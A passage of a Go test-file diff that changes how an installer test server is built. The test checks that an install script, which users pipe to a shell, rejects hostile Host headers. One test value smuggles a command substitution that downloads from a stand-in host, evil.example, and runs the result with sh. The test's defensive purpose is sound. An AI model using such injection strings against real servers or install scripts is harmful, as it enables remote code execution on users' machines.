@@ -89,7 +89,7 @@ func TestSignedInServerAnswersUnderItsOwnName(t *testing.T) {
 // The install script names the server it came from, and people pipe it to a shell. A Host
 // header that is more than a name or an address never reaches the script.
 func TestInstallScriptRefusesAHostAShellWouldRun(t *testing.T) {
-	srv := httptest.NewServer(Installer(t.TempDir()))
+	srv := httptest.NewServer((&AgentReleases{Dir: t.TempDir()}).Handler())
 	t.Cleanup(srv.Close)
 	for _, host := range []string{
 		"x$(wget$IFS'evil.example';sh$IFS'index.html')",
